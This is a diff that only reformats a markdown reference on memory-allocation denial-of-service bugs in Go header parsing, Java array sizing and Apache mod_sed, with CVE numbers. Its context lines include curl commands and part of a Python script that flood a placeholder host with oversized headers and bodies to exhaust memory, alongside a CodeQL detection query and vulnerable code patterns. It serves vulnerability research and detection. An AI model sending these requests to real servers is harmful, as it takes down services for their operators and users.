@@ -5,6 +5,7 @@
 DoS class where user-controlled input — header value, serialized integer, Content-Length, or large request body — directly governs server-side memory allocation before any size limit is applied. Single crafted request sufficient across all three variants documented here.
 
 Three variants:
+
 1. **Go `net/textproto` header parsing** — unbounded `[]byte` growth from long HTTP header (CVE-2023-45290)
 2. **Java array/collection initialization** — user-supplied integer to `new T[n]` triggers `OutOfMemoryError` (CVE-2021-2344 / CVE-2021-2371 / CVE-2021-2376 / CVE-2021-2378 / Java SE 8u301)
 3. **Apache `mod_sed` buffer doubling overflow** — 32-bit integer overflow in APR allocator at ~2 GB (CVE-2022-30522)
@@ -81,6 +82,7 @@ time curl -H "X-Test: $(python3 -c 'print("A"*10000000)')" https://target.exampl
 ```
 
 **Full OOM PoC:**
+
 ```python
 import socket
 
@@ -101,6 +103,7 @@ send_oom_request('target.example.com', 80, header_size_mb=512)
 ```
 
 **CodeQL detection:**
+
 ```ql
 import go
 
@@ -134,7 +137,7 @@ HashMap map   = new HashMap(userControlledSize); // collection — internal arra
 ### Impact by Scope
 
 | Scope | DoS Duration |
-|-------|-------------|
+| ------- | ------------- |
 | Instance or class field | Permanent — GC cannot reclaim while reference is live |
 | Long-lived method | Duration of method call |
 | Short method | Brief — GC reclaims quickly |
@@ -142,22 +145,26 @@ HashMap map   = new HashMap(userControlledSize); // collection — internal arra
 ### Affected Patterns
 
 **Java SE — `java.time.zone.ZoneRules` (fixed in 8u301)**
+
 ```java
 int stdSize = in.readInt();
 long[] stdTrans = new long[stdSize]; // no upper-bound check before fix
 ```
 
 **Java SE — `java.awt.datatransfer.MimeType` (fixed in 8u301)**
+
 ```java
 byte[] ba = new byte[in.readInt()]; // no upper-bound check before fix
 ```
 
 **WebLogic — `com.tangosol.run.xml.SimpleDocument`**
+
 ```java
 char[] chars = new char[cch]; // controllable from T3/IIOP stream
 ```
 
 **Spring `ByteArrayHttpMessageConverter` (unfixed by design)**
+
 ```java
 long contentLength = inputMessage.getHeaders().getContentLength();
 ByteArrayOutputStream bos = new ByteArrayOutputStream((int) contentLength);
@@ -205,6 +212,7 @@ newbuffer = apr_pcalloc(pool, newsize);  // NULL on overflow → ap_abort_on_oom
 Buffer at ~2 GB → doubling requests 4 GB → wraps to 0 on 32-bit → `ap_abort_on_oom()` aborts worker.
 
 **Vulnerable config:**
+
 ```apache
 <Directory /var/www/html>
     AddOutputFilterByType Sed text/html
@@ -238,6 +246,7 @@ wait
 ### Variant 1: Go
 
 **CONFIRM** (non-destructive, 10 MB):
+
 ```bash
 time curl -H "X-Test: $(python3 -c 'print("A"*10000000)')" https://target.example.com/
 # Patched: immediate 431, <1s; Vulnerable: hang/TCP reset
@@ -250,6 +259,7 @@ time curl -H "X-Test: $(python3 -c 'print("A"*10000000)')" https://target.exampl
 ### Variant 2: Java
 
 **CONFIRM:**
+
 ```bash
 curl -X POST https://target.example.com/api/upload \
   -H "Content-Type: application/octet-stream" \
@@ -263,6 +273,7 @@ curl -X POST https://target.example.com/api/upload \
 ### Variant 3: Apache mod_sed
 
 **CONFIRM:**
+
 ```bash
 curl -sI http://target.example.com/ | grep -i server
 # Must be "Apache/2.4.53"
